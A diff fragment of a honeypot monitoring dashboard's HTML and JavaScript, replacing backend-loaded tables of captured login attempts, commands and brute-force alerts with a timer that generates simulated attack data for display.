-      makeBar('chartUsernames', users.map(u => u.username), users.map(u => u.count), 'rgba(56,189,248,.7)', 'rgba(56,189,248,.95)');
-      makeBar('chartPasswords', passwords.map(p => p.password.slice(0, 22)), passwords.map(p => p.count), 'rgba(248,113,113,.7)', 'rgba(248,113,113,.95)');
-      makeBar('chartIps', ips.map(i => i.ip_address), ips.map(i => i.count), 'rgba(251,191,36,.7)', 'rgba(251,191,36,.95)');
-      makeBar('chartCountries', countries.map(c => c.country), countries.map(c => c.count), 'rgba(52,211,153,.7)', 'rgba(52,211,153,.95)');
+  document.getElementById('tG').innerHTML=topN(S.gC,20).map(([k,cnt])=>{
+    const[ip,co,ci2]=k.split('||');
+    return`<tr><td class="mono ip">${esc(ip)}</td><td>${esc(co)}</td><td style="color:var(--text-muted)">${esc(ci2)}</td><td><span class="badge bd">${cnt}</span></td></tr>`;
+  }).join('');
 
-      document.getElementById('recentTable').innerHTML =
-        recent.length
-          ? recent.map(r => `\n              <tr>\n                <td class="mono" style="color:var(--text-muted);font-size:.72rem">${fmtTime(r.timestamp)}</td>\n                <td class="mono ip">${escHtml(r.ip_address)}</td>\n                <td class="mono" style="color:var(--accent)">${escHtml(r.username)}</td>\n                <td class="mono pw">${escHtml(r.password)}</td>\n                <td style="color:var(--text-muted);font-size:.78rem">${escHtml([r.city, r.country].filter(Boolean).join(', ') || 'Unknown')}</td>\n              </tr>`).join('')
-          : '<tr><td colspan="5" style="text-align:center;color:var(--text-dim);padding:2rem">No attempts captured yet</td></tr>';
+  document.getElementById('aC').textContent=S.alerts.length;
+  const al=document.getElementById('aL');
+  al.innerHTML=S.alerts.length===0
+    ?'<div style="padding:2rem;text-align:center;color:var(--text-dim);font-size:.85rem">🟢 No brute-force alerts — system monitoring.</div>'
+    :S.alerts.slice(0,8).map(a=>`
+      <div class="alert-item">
+        <div class="ai">⚠️</div>
+        <div class="ab">
+          <div class="aip">${esc(a.ip)}</div>
+          <div class="am"><span class="badge bd">${a.count} attempts</span> &nbsp; just now</div>
+        </div>
+      </div>`).join('');
 
-      document.getElementById('commandsTable').innerHTML =
-        commands.length
-          ? commands.map(c => `\n              <tr>\n                <td class="mono" style="color:var(--text-muted);font-size:.72rem">${fmtTime(c.timestamp)}</td>\n                <td class="mono ip">${escHtml(c.ip_address)}</td>\n                <td class="mono cmd">${escHtml(c.command)}</td>\n              </tr>`).join('')
-          : '<tr><td colspan="3" style="text-align:center;color:var(--text-dim);padding:2rem">No commands logged yet</td></tr>';
+  document.getElementById('lastUpdate').textContent=new Date().toLocaleTimeString();
+}
 
-      document.getElementById('geoTable').innerHTML =
-        geo.length
-          ? geo.map(g => `\n              <tr>\n                <td class="mono ip">${escHtml(g.ip_address)}</td>\n                <td>${escHtml(g.country)}</td>\n                <td style="color:var(--text-muted)">${escHtml(g.city)}</td>\n                <td><span class="badge badge-danger">${g.count}</span></td>\n              </tr>`).join('')
-          : '<tr><td colspan="4" style="text-align:center;color:var(--text-dim);padding:2rem">No geo data yet</td></tr>';
-
-      const alertCountEl = document.getElementById('alertCount');
-      alertCountEl.textContent = alerts.length;
-      const alertList = document.getElementById('alertList');
-      if (alerts.length === 0) {
-        alertList.innerHTML = '<div class="alert-empty">🟢 No brute-force alerts — all quiet.</div>';
-      } else {
-        alertList.innerHTML = alerts.map(a => `\n          <div class="alert-item">\n            <div class="alert-icon">⚠️</div>\n            <div class="alert-body">\n              <div class="alert-ip">${escHtml(a.ip_address)}</div>\n              <div class="alert-meta">\n                <span class="badge badge-danger">${a.attempt_count} attempts</span>\n                &nbsp; ${timeAgo(a.timestamp)}\n              </div>\n            </div>\n          </div>`).join('');
-      }
-
-      document.getElementById('lastUpdate').textContent = new Date().toLocaleTimeString();
-
-    } catch (err) {
-      console.error('Dashboard refresh error:', err);
+function tick(){
+  const burst=ri(1,4);
+  for(let i=0;i<burst;i++){
+    const ip=Math.random()<0.25?rIp():pick([...S.ips]);
+    S.ips.add(ip);
+    const ci=ri(0,CO.length-1);
+    const u=pick(UN),p=pick(PW),ts=now();
+    S.att.unshift({ts,ip,u,p,co:CO[ci],ci2:CI[ci]});
+    if(S.att.length>50)S.att.pop();
+    S.total++;S.today++;
+    S.ipC[ip]=(S.ipC[ip]||0)+1;
+    S.uC[u]=(S.uC[u]||0)+1;
+    S.pC[p]=(S.pC[p]||0)+1;
+    S.coC[CO[ci]]=(S.coC[CO[ci]]||0)+1;
+    const gk=`${ip}||${CO[ci]}||${CI[ci]}`;
+    S.gC[gk]=(S.gC[gk]||0)+1;
+    if(Math.random()<0.3){
+      const cmd=pick(CM);
+      S.cmList.unshift({ts,ip,cmd});
+      if(S.cmList.length>30)S.cmList.pop();
+      S.cmds++;
+    }
+    if(S.ipC[ip]%6===0&&Math.random()<0.4){
+      S.sess++;
+      S.alerts.unshift({ip,count:S.ipC[ip]});
+      if(S.alerts.length>10)S.alerts.pop();
     }
   }
+  S.tl[23]+=burst;
+  render();
+}
 
-  loadDashboard();
-  setInterval(loadDashboard, REFRESH_MS);
+render();
+setInterval(tick,2000);
 </script>
 </body>
 </html>
